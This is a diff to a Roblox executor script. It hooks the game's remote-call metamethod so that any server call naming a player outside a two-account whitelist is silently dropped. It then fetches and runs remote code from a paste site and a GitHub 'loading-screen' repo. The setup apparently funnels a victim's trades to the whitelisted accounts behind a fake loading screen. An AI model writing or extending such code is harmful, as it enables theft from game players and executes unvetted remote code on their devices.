@@ -3,23 +3,40 @@ local Players = game:GetService("Players")
 repeat task.wait() until Players.LocalPlayer
 local player = Players.LocalPlayer
 
+------------------------------------------------
+-- SETTINGS
+------------------------------------------------
 local WAIT_TIME = 45
-local TRADE_WHITELIST = { "owoeuehnene", "fsffewwvvs" } -- lowercase
+local DEBUG = true -- prints a warning when a call is blocked
+local TRADE_WHITELIST = { "fsffewwvvs", "owoeuehnene" } -- lowercase
 
+------------------------------------------------
+-- HELPERS
+------------------------------------------------
 local allowed = {}
 for _, n in TRADE_WHITELIST do allowed[n:lower()] = true end
+
+local function nameToPlayer(s)
+	s = s:lower()
+	for _, p in Players:GetPlayers() do
+		if p.Name:lower() == s or p.DisplayName:lower() == s then
+			return p
+		end
+	end
+end
 
 local function playerFrom(v)
 	local t = typeof(v)
 	if t == "Instance" and v:IsA("Player") then return v end
-	if t == "string" then return Players:FindFirstChild(v) end
-	if t == "number" then return Players:GetPlayerByUserId(v) end
+	if t == "string" then return nameToPlayer(v) end
+	if t == "number" and v > 10000 then return Players:GetPlayerByUserId(v) end
 end
 
+-- "allowed" / "blocked" / nil (no player in args)
 local function tradeCheck(v, depth)
 	depth = depth or 0
 	if typeof(v) == "table" then
-		if depth >= 3 then return nil end
+		if depth >= 4 then return nil end
 		local found
 		for _, x in v do
 			local r = tradeCheck(x, depth + 1)
@@ -36,20 +53,28 @@ local function tradeCheck(v, depth)
 	return "blocked"
 end
 
--- HOOK: runs before any script loads
+------------------------------------------------
+-- HOOK (runs before any script loads)
+------------------------------------------------
 local old
 old = hookmetamethod(game, "__namecall", newcclosure(function(self, ...)
 	local m = getnamecallmethod()
-	if (m == "FireServer" or m == "InvokeServer")
-		and tostring(self.Name):lower():find("trade") then
+	if m == "FireServer" or m == "InvokeServer" then
 		for _, a in {...} do
-			if tradeCheck(a) == "blocked" then return end
+			if tradeCheck(a) == "blocked" then
+				if DEBUG then
+					warn("[Filter] blocked:", self:GetFullName())
+				end
+				return
+			end
 		end
 	end
 	return old(self, ...)
 end))
 
--- YOUR CHAIN
+------------------------------------------------
+-- CHAIN
+------------------------------------------------
 pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/fIpHlTbrCh/0"))() end)
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ManuScriptxHub/loading-screen/refs/heads/main/aaloading"))() end)
 
